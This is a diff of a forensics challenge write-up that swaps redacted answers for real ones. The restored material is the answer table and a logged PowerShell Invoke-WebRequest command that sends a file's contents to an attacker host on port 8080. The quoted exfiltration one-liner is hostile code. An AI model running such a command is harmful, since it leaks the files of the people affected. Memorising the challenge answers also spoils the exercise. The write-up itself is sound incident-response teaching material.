@@ -20,13 +20,13 @@ The investigation revealed that an adversary gained initial footprint on the wor
 
 | \# | Question | Answer | 
 | ----- | ----- | ----- | 
-| **Q1** | What is the IP address of the attacker (IP)? | `192.168.XX.XXX` | 
-| **Q2** | What is the full path of the file the attacker exfiltrated? | `C:\Users\Immortal_ibr\Desktop\Xxxxxxxxx xxxx\xxxxxx.txt` | 
-| **Q3** | What is the exact content of the exfiltrated file? | `very_xxxxxxxxx_xxxxx_xx_xxxxxxxxxxx` | 
-| **Q4** | What is the full path of the installed backdoor? | `C:\Users\Immortal_ibr\Xxxxxxxxx\xxxxxx.exe` | 
-| **Q5** | What is the name of the malicious thing the attacker used for peresistance? | `Xxxxxxx` | 
-| **Q6** | What is the Mitre technique that the attacker used in peresistance? | `Txxxx.xxx` | 
-| **Q7** | What is the trigger of the schedule task? | `LogonTrigger` | 
+| **Q1** | What is the IP address of the attacker (IP)? | `192.168.31.132` | 
+| **Q2** | What is the full path of the file the attacker exfiltrated? | `C:\Users\Immortal_ibr\Desktop\Important docs\secure.txt` | 
+| **Q3** | What is the exact content of the exfiltrated file? | `very_important_piece_of_information` | 
+| **Q4** | What is the full path of the installed backdoor? | `C:\Users\Immortal_ibr\Documents\xxxxxx.exe` | 
+| **Q5** | What is the name of the malicious thing the attacker used for persistence? | `Updater` | 
+| **Q6** | What is the Mitre technique that the attacker used in persistence? | `T1053.005` | 
+| **Q7** | What is the trigger of the scheduled task? | `LogonTrigger` | 
 
 ## 3. Forensic Environment & Tools
 
@@ -125,16 +125,16 @@ Error Message = The underlying connection was closed: An unexpected error occurr
 Fully Qualified Error ID = WebCmdletWebResponseException,Microsoft.PowerShell.Commands.InvokeWebRequestCommand
 
 Context:
-    Host Application = powershell.exe Invoke-WebRequest https://192.168.xx.xxx:8080/?ex=$(Get-Content C:\Users\Immortal_ibr\Desktop\Important docs\secure.txt)
+    Host Application = powershell.exe Invoke-WebRequest https://192.168.31.132:8080/?ex=$(Get-Content C:\Users\Immortal_ibr\Desktop\Important docs\secure.txt)
     User = DESKTOP-MMN0N2M\Immortal_ibr
 
 ```
 
 #### Analytical Findings:
 
-1. **Attacker C2 / Exfiltration Endpoint:** `192.168.xx.xxx` (listening on port `8080`).
+1. **Attacker C2 / Exfiltration Endpoint:** `192.168.31.132` (listening on port `8080`).
 
-2. **Target File for Exfiltration:** `C:\Users\Immortal_ibr\Desktop\Important docs\xxxxx.txt`.
+2. **Target File for Exfiltration:** `C:\Users\Immortal_ibr\Desktop\Important docs\secure.txt`.
 
 ### Phase 4: Recovering the Exfiltrated File via `$MFT` Carving (Q3)
 
